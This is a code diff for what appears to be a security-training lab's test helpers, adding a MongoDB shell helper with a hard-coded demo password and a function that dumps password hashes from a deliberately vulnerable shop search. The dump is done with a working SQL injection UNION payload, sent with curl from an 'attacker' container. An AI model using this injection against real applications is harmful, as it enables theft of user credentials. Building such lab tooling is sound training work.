@@ -4,6 +4,7 @@ import { promisify } from "node:util";
 import { MAILBOXES } from "../../mail/src/mailboxes.ts";
 import type { Mode } from "../../packages/trace/src/types.ts";
 import { parseVariant } from "../../presenter/src/content/parse.ts";
+import { SEED_PASSWORDS } from "../../targets/shop/src/a02/seed-passwords.ts";
 
 const run = promisify(execFile);
 const port = (name: string, fallback: number) => process.env[name] ?? String(fallback);
@@ -529,4 +530,40 @@ export async function resetA10(): Promise<void> {
   }
   const partner = await compose("exec", "-T", "partner", "node", "-e", "fetch('http://127.0.0.1:80/__log/reset',{method:'POST'}).then(r=>r.text()).then(t=>process.exit(t==='ok'?0:1),()=>process.exit(1))");
   if (partner.code !== 0) throw new Error(`the partner's log reset failed: ${partner.stdout}${partner.stderr}`);
+}
+
+// --- A02 (shop) ---
+
+/** Runs JavaScript in mongosh as the shop's own user on the Club database (fake demo password). */
+export function clubShell(js: string): Promise<{ code: number; stdout: string; stderr: string }> {
+  return compose("exec", "-T", "mongo", "mongosh", "--quiet", "--norc", "-u", "shop", "-p", "nordvik-demo-not-secret", "--authenticationDatabase", "club", "club", "--eval", js); // secret-scan:allow
+}
+
+/** Deletes every Club points grant, so each A02 shop test starts from the members' base points. */
+export async function resetA02Shop(): Promise<void> {
+  const r = await clubShell("db.points_grants.deleteMany({}).acknowledged");
+  if (r.code !== 0 || r.stdout.trim() !== "true") throw new Error(`resetA02Shop failed: ${r.stdout}${r.stderr}`);
+}
+
+const decodeEntities = (s: string): string => s.replace(/&#39;/g, "'").replace(/&quot;/g, '"').replace(/&lt;/g, "<").replace(/&gt;/g, ">").replace(/&amp;/g, "&");
+
+/**
+ * The dump of a hashing lesson, as the lesson takes it (R5): the live A03 `sqli-union-enumeration`
+ * Vulnerable search, mounted at `search` in the variant's mode, asked from the attacker box for
+ * `username, 0, password_hash` of the mode's scope. Returns `user:hash` lines (the stolen rows of the
+ * shop's results table: name cell, description cell), every page, one line per seeded account.
+ */
+export async function shopDump(id: string, mode: string): Promise<string> {
+  const q = `x' UNION SELECT username, 0, password_hash FROM password_store WHERE scope = '${id}/${mode}' -- -`;
+  const names = new Set(SEED_PASSWORDS.map((s) => s.username));
+  const found = new Map<string, string>();
+  for (let page = 1; page <= 20; page++) {
+    const url = `http://10.68.0.11:3000/v/${id}/${mode}/search`;
+    const r = await inAttacker([`curl -s -G ${JSON.stringify(url)} --data-urlencode ${JSON.stringify(`q=${q}`)} --data-urlencode page=${page}`]);
+    if (r.code !== 0) throw new Error(`shopDump: curl failed: ${r.stderr}`);
+    const rows = [...r.stdout.matchAll(/<tr><td class="cell-clip">(.*?)<\/td><td class="cell-clip muted-cell">(.*?)<\/td><td class="num">/g)];
+    for (const m of rows) if (names.has(decodeEntities(m[1]!))) found.set(decodeEntities(m[1]!), decodeEntities(m[2]!));
+    if (!/>Next<\/a>/.test(r.stdout)) break;
+  }
+  return SEED_PASSWORDS.filter((s) => found.has(s.username)).map((s) => `${s.username}:${found.get(s.username)}`).join("\n");
 }
